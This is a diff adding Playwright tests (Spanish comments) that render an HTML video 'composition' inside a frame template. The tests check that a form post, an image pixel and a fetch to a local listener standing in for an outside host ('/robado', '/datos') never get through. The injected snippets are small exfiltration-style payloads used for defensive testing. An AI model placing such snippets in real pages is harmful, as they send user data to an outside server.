@@ -590,3 +590,63 @@ test(
     }
   },
 );
+
+/** Un servidor local que cuenta las peticiones que le llegan: lo que la página logró mandar fuera. */
+async function listener() {
+  const { createServer } = await import('node:http');
+  const hits: string[] = [];
+  const server = createServer((request, response) => {
+    hits.push(`${request.method} ${request.url}`);
+    response.end('ok');
+  });
+  await new Promise<void>((done) => server.listen(0, '127.0.0.1', done));
+  const { port } = server.address() as { port: number };
+  return { hits, url: `http://127.0.0.1:${port}`, close: () => new Promise((done) => server.close(done)) };
+}
+
+test(
+  'la política del marco no deja que la composición envíe un formulario fuera',
+  { skip: shell ? false : 'no hay headless shell de playwright' },
+  async () => {
+    const outside = await listener();
+    const marco = readFileSync(join(import.meta.dirname, 'fixtures', 'workspace', 'templates', 'reel-marco.html'), 'utf8');
+    const composition = `<form id="f" method="post" action="${outside.url}/robado"><input name="x" value="1"></form>`;
+    const html = localGsap(
+      withoutNetwork(buildCompositionHtml(marco, '', compositionData('One', beats, 'AGENTE'), composition)),
+      `<script>${readFileSync(gsapPath(), 'utf8')}</script>`,
+    );
+    const browser = await chromium.launch({ executablePath: shell });
+    try {
+      const page = await browser.newPage();
+      await page.setContent(html);
+      await page.evaluate(() => (document.getElementById('f') as HTMLFormElement).submit());
+      await page.waitForTimeout(500);
+      assert.deepEqual(outside.hits, []);
+    } finally {
+      await browser.close();
+      await outside.close();
+    }
+  },
+);
+
+test(
+  'al verificar la composición el navegador no llega a la red aunque la página no traiga su política',
+  { skip: shell ? false : 'no hay headless shell de playwright' },
+  async () => {
+    const outside = await listener();
+    const dir = mkdtempSync(join(tmpdir(), 'frames-'));
+    try {
+      const marco = readFileSync(join(import.meta.dirname, 'fixtures', 'workspace', 'templates', 'reel-marco.html'), 'utf8');
+      const composition = `<img src="${outside.url}/pixel.gif"><script>fetch('${outside.url}/datos').catch(() => {});</script>`;
+      const data = compositionData('One', beats, 'AGENTE');
+      // Sin withoutNetwork: la verificación no depende solo de la política de la página.
+      const html = localGsap(buildCompositionHtml(marco, '', data, composition), `<script>${readFileSync(gsapPath(), 'utf8')}</script>`);
+      const frames = beats.map((_, index) => join(dir, `v1-beat-${index + 1}.jpg`));
+      await verifyComposition(shell, html, { data, width: 1080, height: 1920, frames });
+      assert.deepEqual(outside.hits, []);
+    } finally {
+      rmSync(dir, { recursive: true, force: true });
+      await outside.close();
+    }
+  },
+);
